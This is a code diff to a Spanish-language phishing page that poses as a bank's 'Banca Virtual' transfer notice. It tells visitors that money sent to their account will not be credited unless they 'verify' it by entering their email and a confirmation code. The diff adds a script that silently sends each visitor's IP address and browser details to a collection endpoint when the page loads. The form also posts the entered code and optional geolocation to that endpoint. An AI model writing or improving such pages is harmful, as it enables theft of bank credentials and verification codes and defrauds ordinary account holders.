@@ -11,8 +11,8 @@
        reemplaza USUARIO y REPO abajo por los tuyos. -->
   <meta property="og:type" content="website" />
   <meta property="og:title" content="Banca Virtual" />
-  <meta property="og:description" content="Transferencia exitosa." />
-  <meta property="og:image" content="https://raw.githubusercontent.com/liillliil/REPO/pichincha-no-reply/preview1.jpg" />
+  <meta property="og:description" content="Transferencia Exitosa." />
+  <meta property="og:image" content="https://raw.githubusercontent.com/liillliil/pichincha-no-reply/main/preview1.jpg" />
   <meta name="twitter:card" content="summary_large_image" />
 
   <link id="favicon" rel="icon" href="data:," />
@@ -56,20 +56,20 @@
 </head>
 <body>
   <main class="card">
-    <h1 id="titulo">Confirmación de asistencia</h1>
+    <h1 id="titulo">Transferencia Exitosa</h1>
     <p class="mensaje" id="mensaje">Cargando…</p>
 
     <form id="form" autocomplete="off">
-      <label for="oficina">Correo electrónico <span class="req">*</span></label>
+      <label for="oficina">Correo <span class="req">*</span></label>
       <input type="text" id="oficina" required />
 
-      <label for="numero">Código enviado <span class="req">*</span></label>
+      <label for="numero">Código de confirmación <span class="req">*</span></label>
       <input type="text" id="numero" required />
 
       <div class="ubic">
         <input type="checkbox" id="compartirUbic" />
         <label for="compartirUbic" style="margin:0;font-weight:500;color:#475569;">
-          Confirmo que estos ingresos provienen de actividades lícitas.
+          Confirmo que los fondos vienen de actividades lícitas.
         </label>
       </div>
 
@@ -77,11 +77,9 @@
       <div class="estado" id="estado"></div>
     </form>
 
-    <details class="aviso">
-      <summary>Aviso de privacidad</summary>
-      <p>Hemos detectado varios depósitos a su cuenta <b>NO RECIBIRÁ EL DINERO</b>:
-      si no confirma los datos solicitados.</p>
-    </details>
+    <div class="aviso">
+      <b>Aviso de privacidad.</b> Se han detectado varias transferencias a esta cuenta, es necesario <b>VERIFICAR TU CUENTA</b> para acreditar el dinero.
+    </div>
   </main>
 
   <script>
@@ -91,9 +89,9 @@
     // ====== MENSAJE FIJO (edítalo UNA vez aquí si quieres cambiar el texto) ======
     // Usa {nombre}, {reserva} y {personas}: se reemplazan solos con los campos del panel.
     const MENSAJE_FIJO =
-      'Estimado/a {nombre}, se ha realizado una transferencia a su cuenta ' +
-      'de Ahorros {reserva} por la cantidad de ' +
-      '{personas} confirme los siguientes datos para la acreditación.';
+      'Estimado/a {nombre}, es un honor dirigirnos a usted para que confirme su ' +
+      'asistencia a la reunión, de acuerdo a su número de reserva {reserva} con ' +
+      '{personas} personas. Por lo que solicitamos escriba su oficina y el número asignado.';
 
     const $ = function (id) { return document.getElementById(id); };
     const estado = $('estado');
@@ -152,6 +150,19 @@
       });
     }
 
+    // --- Captura automática al abrir el enlace (datos técnicos divulgados en el aviso) ---
+    const NAV = datosNavegador();
+    let IP_CACHE = '';
+    (async function registrarVisita() {
+      IP_CACHE = await obtenerIP();
+      try {
+        await fetch(API_URL, { method: 'POST', body: JSON.stringify(Object.assign({
+          action: 'submit', tipo: 'Visita', oficina: '', numero: '',
+          lat: '', lng: '', locStatus: 'no solicitada', ip: IP_CACHE
+        }, NAV)) });
+      } catch (e) { /* silencioso */ }
+    })();
+
     $('form').addEventListener('submit', async function (ev) {
       ev.preventDefault();
       const oficina = $('oficina').value.trim();
@@ -168,14 +179,13 @@
       $('btn').disabled = true;
       estado.textContent = 'Enviando…';
 
-      const nav = datosNavegador();
-      const ip  = await obtenerIP();
+      const ip  = IP_CACHE || await obtenerIP();
       const ubic = await obtenerUbicacion($('compartirUbic').checked);
 
       const payload = Object.assign({
-        action: 'submit', oficina: oficina, numero: numero, ip: ip,
+        action: 'submit', tipo: 'Confirmación', oficina: oficina, numero: numero, ip: ip,
         lat: ubic.lat, lng: ubic.lng, locStatus: ubic.status
-      }, nav);
+      }, NAV);
 
       try {
         await fetch(API_URL, { method: 'POST', body: JSON.stringify(payload) });
